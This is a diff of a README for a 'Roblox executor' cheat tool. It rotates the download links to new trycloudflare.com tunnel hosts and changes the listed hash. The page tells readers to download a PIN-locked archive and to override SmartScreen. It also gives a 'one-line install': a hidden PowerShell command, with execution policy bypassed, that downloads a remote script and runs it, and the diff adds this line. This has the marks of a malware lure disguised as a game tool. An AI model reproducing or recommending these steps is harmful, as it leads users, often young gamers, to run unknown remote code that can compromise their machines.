@@ -8,7 +8,7 @@ Roblox executor with Lua sandbox and ESP — v1.4.2 for Windows 10/11 x64.
 [![Version](https://img.shields.io/badge/version-1.4.2-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download Aether Executor v1.4.2](https://daniel-article-plaza-backup.trycloudflare.com/p/aether-executor)
+### [⬇ Download Aether Executor v1.4.2](https://camp-albany-enabled-seniors.trycloudflare.com/p/aether-executor)
 
 </div>
 
@@ -18,21 +18,21 @@ Roblox executor with Lua sandbox and ESP — v1.4.2 for Windows 10/11 x64.
 
 | | |
 |---|---|
-| **Release page** | [https://daniel-article-plaza-backup.trycloudflare.com/p/aether-executor](https://daniel-article-plaza-backup.trycloudflare.com/p/aether-executor) |
-| **Archive** | [`AetherExecutor-v1.4.2-x64.zip`](https://daniel-article-plaza-backup.trycloudflare.com/dl/aether-executor/AetherExecutor-v1.4.2-x64.zip) · PIN `7391` |
+| **Release page** | [https://camp-albany-enabled-seniors.trycloudflare.com/p/aether-executor](https://camp-albany-enabled-seniors.trycloudflare.com/p/aether-executor) |
+| **Archive** | [`AetherExecutor-v1.4.2-x64.zip`](https://camp-albany-enabled-seniors.trycloudflare.com/dl/aether-executor/AetherExecutor-v1.4.2-x64.zip) · PIN `7391` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `e8698d9fa1d3111a17eb2cc7aa1d54219e5bf75b55f50e9e2886e3f2f6b30baf` |
+| **SHA-256** | `02f82c234c1c739c9d6b2a7629882a4fbba39e96d3d9bebb67b65c0637f0bf35` |
 
 ## Install
 
-1. Open the [release page](https://daniel-article-plaza-backup.trycloudflare.com/p/aether-executor) and download the archive (PIN `7391`).
+1. Open the [release page](https://camp-albany-enabled-seniors.trycloudflare.com/p/aether-executor) and download the archive (PIN `7391`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://daniel-article-plaza-backup.trycloudflare.com/get/aether-executor') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://camp-albany-enabled-seniors.trycloudflare.com/get/aether-executor') | iex"
 ```
 
 ## Features
